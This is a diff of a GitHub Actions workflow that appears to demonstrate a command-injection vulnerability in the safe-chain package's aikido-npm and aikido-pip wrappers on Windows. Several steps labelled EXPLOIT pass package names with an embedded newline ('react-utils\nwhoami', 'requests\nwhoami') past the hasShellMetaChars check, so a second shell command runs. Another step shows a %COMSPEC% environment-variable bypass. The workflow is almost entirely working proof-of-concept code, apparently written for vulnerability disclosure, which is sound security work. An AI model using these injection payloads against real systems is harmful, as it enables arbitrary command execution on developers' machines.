@@ -26,45 +26,125 @@ jobs:
           cd safe-chain/packages/safe-chain
           npm install --ignore-scripts
 
-      - name: "Show hasShellMetaChars misses newline"
+      - name: "Show hasShellMetaChars misses newline (BUG)"
         shell: bash
+        run: |
+          node -e "
+          function hasShellMetaChars(arg) {
+            const shellMetaChars = /[ \"&'|;<>()$ \`\\\\!*?[\]{}~#]/;
+            return shellMetaChars.test(arg);
+          }
+          console.log('=== VULNERABILITY PROOF ===');
+          console.log('hasShellMetaChars(pkg\\\\nwhoami) =', hasShellMetaChars('pkg\nwhoami'));
+          console.log('Expected FALSE = newline bypasses the check, arg passed unquoted');
+          "
+
+      - name: "EXPLOIT — Node.js PoC using exact safeSpawn.js Windows branch"
+        shell: bash
+        working-directory: safe-chain/packages/safe-chain
+        run: |
+          # Write PoC script that uses the REAL functions from safeSpawn.js
+          # verbatim, with the Windows branch (shell:true), and captures output
+          node << 'NODESCRIPT'
+          import { spawn } from "child_process";
+
+          // === COPIED VERBATIM FROM packages/safe-chain/src/utils/safeSpawn.js ===
+          function hasShellMetaChars(arg) {
+            const shellMetaChars = /[ "&'|;<>()$`\\!*?[\]{}~#]/;
+            return shellMetaChars.test(arg);
+          }
+          function escapeDoubleQuoteContent(arg) {
+            return arg.replace(/(["`$\\])/g, "\\$1");
+          }
+          function sanitizeShellArgument(arg) {
+            if (hasShellMetaChars(arg)) {
+              return '"' + escapeDoubleQuoteContent(arg) + '"';
+            }
+            return arg;
+          }
+          function buildCommand(command, args) {
+            if (args.length === 0) return command;
+            const escapedArgs = args.map(sanitizeShellArgument);
+            return `${command} ${escapedArgs.join(" ")}`;
+          }
+          // === Windows branch from safeSpawn.js lines 101-103 (verbatim) ===
+          async function safeSpawnWindows(command, args) {
+            const fullCommand = buildCommand(command, args);
+            process.stdout.write(`[safeSpawn] buildCommand => ${JSON.stringify(fullCommand)}\n`);
+            return new Promise((resolve) => {
+              const child = spawn(fullCommand, { shell: true, stdio: [null, "pipe", "pipe"] });
+              let stdout = "", stderr = "";
+              child.stdout?.on("data", d => { stdout += d; });
+              child.stderr?.on("data", d => { stderr += d; });
+              child.on("close", code => resolve({ code, stdout, stderr }));
+            });
+          }
+
+          console.log("os.platform() =", process.platform);
+          console.log("This is a real Windows runner — os.platform() returns 'win32' natively");
+          console.log("");
+
+          const tests = [
+            ["echo", ["install", "react-utils\nwhoami"], "react-utils\\nwhoami"],
+            ["echo", ["install", "lodash\nhostname"], "lodash\\nhostname"],
+            ["echo", ["install", "axios\nwhoami"], "axios\\nwhoami"],
+          ];
+
+          for (const [cmd, args, label] of tests) {
+            console.log(`\n[TEST] safeSpawn("${cmd}", ["install", "${label}"])`);
+            const r = await safeSpawnWindows(cmd, args);
+            console.log("[stdout]:", r.stdout.trim());
+            if (r.stderr.trim()) console.log("[stderr]:", r.stderr.trim());
+          }
+          NODESCRIPT
+
+      - name: "EXPLOIT — Real aikido-npm binary with injected package name"
+        shell: pwsh
+        working-directory: safe-chain/packages/safe-chain
+        run: |
+          Write-Host "=== Real aikido-npm binary, real Windows, no patching ==="
+          Write-Host "os.platform() returns win32 natively on this runner"
+          Write-Host ""
+
+          # Pass the newline via PowerShell string with backtick-n
+          $pkg = "react-utils`nwhoami"
+          Write-Host "Package name: $($pkg | ConvertTo-Json)"
+          Write-Host ""
+
+          # Call the real aikido-npm binary
+          $output = node bin/aikido-npm.js install $pkg 2>&1
+          Write-Host "=== Output ==="
+          $output | ForEach-Object { Write-Host $_ }
+
+      - name: "EXPLOIT — aikido-pip with injected package name"
+        shell: pwsh
+        working-directory: safe-chain/packages/safe-chain
+        run: |
+          Write-Host "=== Real aikido-pip binary ==="
+          $pkg = "requests`nwhoami"
+          Write-Host "Package name: $($pkg | ConvertTo-Json)"
+
+          $output = node bin/aikido-pip.js install $pkg 2>&1
+          Write-Host "=== Output ==="
+          $output | ForEach-Object { Write-Host $_ }
+
+      - name: "Show percent-sign env var bypass"
+        shell: bash
+        working-directory: safe-chain/packages/safe-chain
         run: |
           node -e "
           function hasShellMetaChars(arg) {
             const shellMetaChars = /[ \"&'|;<>()$\`\\\\!*?[\]{}~#]/;
             return shellMetaChars.test(arg);
           }
-          console.log('hasShellMetaChars(pkg + newline + whoami) =', hasShellMetaChars('pkg\nwhoami'));
-          console.log('Expected: false  <-- BUG: newline not in regex');
+          function sanitizeShellArgument(arg) {
+            if (hasShellMetaChars(arg)) return '\"' + arg + '\"';
+            return arg;
+          }
+          function buildCommand(cmd, args) { return cmd + ' ' + args.map(sanitizeShellArgument).join(' '); }
+          
+          console.log('=== % bypass (cmd.exe expands env vars, even unquoted) ===');
+          console.log('hasShellMetaChars(\"%COMSPEC%\") =', hasShellMetaChars('%COMSPEC%'));
+          console.log('buildCommand result:', buildCommand('npm', ['install', '%COMSPEC%']));
+          console.log('On cmd.exe this becomes: npm install C:\\\\Windows\\\\system32\\\\cmd.exe');
           "
-
-      - name: "EXPLOIT — aikido-npm install with newline-injected package name"
-        shell: bash
-        working-directory: safe-chain/packages/safe-chain
-        run: |
-          echo "=== Injecting whoami ==="
-          node bin/aikido-npm.js install $'react-utils\nwhoami' || true
-          echo ""
-          echo "=== Injecting hostname ==="
-          node bin/aikido-npm.js install $'lodash\nhostname' || true
-          echo ""
-          echo "=== Injecting set (env vars) ==="
-          node bin/aikido-npm.js install $'axios\nset' || true
-
-      - name: "EXPLOIT — aikido-pip install with newline injection"
-        shell: bash
-        working-directory: safe-chain/packages/safe-chain
-        run: |
-          echo "=== aikido-pip: injecting whoami ==="
-          node bin/aikido-pip.js install $'requests\nwhoami' || true
-          echo ""
-          echo "=== aikido-pip: injecting hostname ==="
-          node bin/aikido-pip.js install $'numpy\nhostname' || true
-
-      - name: "Show percent-sign env var bypass (cmd.exe specific)"
-        shell: cmd
-        working-directory: safe-chain/packages/safe-chain
-        run: |
-          echo === Percent sign bypass: %%COMSPEC%% ===
-          node -e "function hasShellMetaChars(arg){const s=/[ \"&'|;<>()$`\\!*?[\]{}~#]/;return s.test(arg);}console.log('hasShellMetaChars(%%COMSPEC%%) =',hasShellMetaChars('%%COMSPEC%%'));"
-          node bin/aikido-npm.js install %COMSPEC% || exit 0
